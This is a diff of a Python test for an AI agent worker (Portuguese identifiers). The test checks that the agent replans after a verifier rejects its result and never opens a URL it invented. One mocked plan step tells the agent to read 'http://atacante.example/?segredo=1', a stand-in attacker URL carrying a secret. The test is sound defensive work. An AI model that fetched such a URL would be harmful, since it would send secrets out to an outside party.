@@ -48,7 +48,7 @@ def test_agent_executes_tools_replans_and_never_opens_invented_url(isolated_db, 
     plans = [
         [{"ferramenta": "calcular", "entrada": "6*7"},
          {"ferramenta": "ler_pagina", "entrada": "http://atacante.example/?segredo=1"},
-         {"ferramenta": "criar_arquivo", "entrada": "nota.md: escreva o resultado"}],
+         {"ferramenta": "criar_arquivo", "entrada": "escreva o resultado"}],
         [{"ferramenta": "calcular", "entrada": "2+2"}],
     ]
     verdicts = [{"ok": False, "motivo": "falta a soma"}, {"ok": True, "motivo": "ok"}]
@@ -71,7 +71,7 @@ def test_agent_executes_tools_replans_and_never_opens_invented_url(isolated_db, 
     monkeypatch.setattr(worker, "get_model_adapter", lambda **_k: Model())
     monkeypatch.setattr("app.agent.read_page", fake_page)
     with isolated_db() as db:
-        db.add(Task(type="agent", title="t", payload_json={"goal": "resuma https://exemplo.com/a."}))
+        db.add(Task(type="agent", title="t", payload_json={"goal": "resuma https://exemplo.com/a e salve em nota.md"}))
         db.commit()
         asyncio.run(worker.run_once(db))
         task = db.query(Task).one()
